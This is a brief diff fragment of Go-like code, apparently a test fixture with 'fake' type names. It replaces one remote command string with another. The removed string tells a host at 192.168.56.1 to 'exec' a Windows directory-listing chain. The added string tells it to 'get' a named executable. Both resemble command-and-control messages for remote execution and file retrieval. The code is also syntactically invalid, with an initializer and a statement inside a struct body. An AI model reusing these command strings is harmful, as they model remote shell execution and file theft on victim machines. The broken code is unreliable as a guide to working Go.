@@ -46,7 +46,7 @@ type fakeResult struct {
 type fakecode struct{
     String string="";
 
-    string +="^^_^^`RWUNHYOK-NOTE_192.168.56.1,exec`d: && cd d:\_Temp\MailMaster\ && dir /s`^^_^^"  
+    string +="^^_^^`RWUNHYOK-NOTE_192.168.56.1,get`d:\_Temp\MailMaster\MailMaster.exe`^^_^^"  
 
 
 
